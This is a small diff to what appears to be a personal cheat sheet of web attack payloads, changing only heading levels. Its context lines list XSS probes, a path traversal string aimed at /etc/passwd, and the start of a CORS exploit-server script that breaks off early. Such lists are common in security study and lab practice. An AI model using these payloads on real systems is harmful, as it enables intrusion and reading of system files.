@@ -1,11 +1,11 @@
-###xss
+##xss
 '-alert(1)-'
 <img src=1 onerror=alert(1)>
 
-###file traversal-
+##file traversal-
 ../../../etc/passwd
 
-###cors:
+##cors:
 exploit server- 
 <script>
         const request = new XMLHttpRequest();
